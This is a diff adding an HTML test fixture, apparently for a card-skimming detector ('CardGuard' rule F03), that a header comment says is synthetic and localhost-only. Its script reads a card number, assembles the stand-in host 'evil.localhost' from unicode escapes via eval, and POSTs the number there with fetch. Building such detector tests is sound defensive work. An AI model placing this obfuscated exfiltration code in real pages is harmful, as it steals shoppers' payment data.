@@ -1,0 +1,37 @@
+<!doctype html>
+<!-- SYNTHETIC TEST FIXTURE — localhost only. Not a real skimmer. -->
+<!-- Purpose: exercise CardGuard rule F03 (T18). Technique: obfuscated payload
+     built at runtime with \u-escaped strings (eval'd assembler) and sent in a
+     body; the string content (not the source) is what must be matched.
+     Blast radius: none. -->
+<html lang="en">
+  <head><meta charset="utf-8" /><title>T18 unicode-escaped eval</title></head>
+  <body>
+    <label for="card">Card number</label>
+    <input id="card" autocomplete="cc-number" inputmode="numeric" maxlength="19" />
+    <button id="go" type="button">Run</button>
+    <script>
+      const params = new URLSearchParams(location.search);
+      window.__cgReady = true;
+      document.getElementById("go").addEventListener("click", () => {
+        const pan = params.get("pan") ?? document.getElementById("card").value;
+        const started = Date.now();
+        // Assemble "http://evil.localhost:8080/t18" without ever writing the
+        // destination literally; the PAN stays in the typed-field memory and
+        // the outbound body.
+        const escaped =
+          "\\u0068\\u0074\\u0074\\u0070\\u003a\\u002f\\u002f\\u0065\\u0076\\u0069\\u006c" +
+          "\\u002e\\u006c\\u006f\\u0063\\u0061\\u006c\\u0068\\u006f\\u0073\\u0074" +
+          "\\u003a\\u0038\\u0030\\u0038\\u0030\\u002f\\u0074\\u0031\\u0038";
+        const destination = eval(`"${escaped}"`);
+        void fetch(destination, {
+          method: "POST",
+          mode: "no-cors",
+          body: pan,
+          headers: { "x-cardguard-channel": "t18" },
+        });
+        window.__cgSettled = { started };
+      });
+    </script>
+  </body>
+</html>
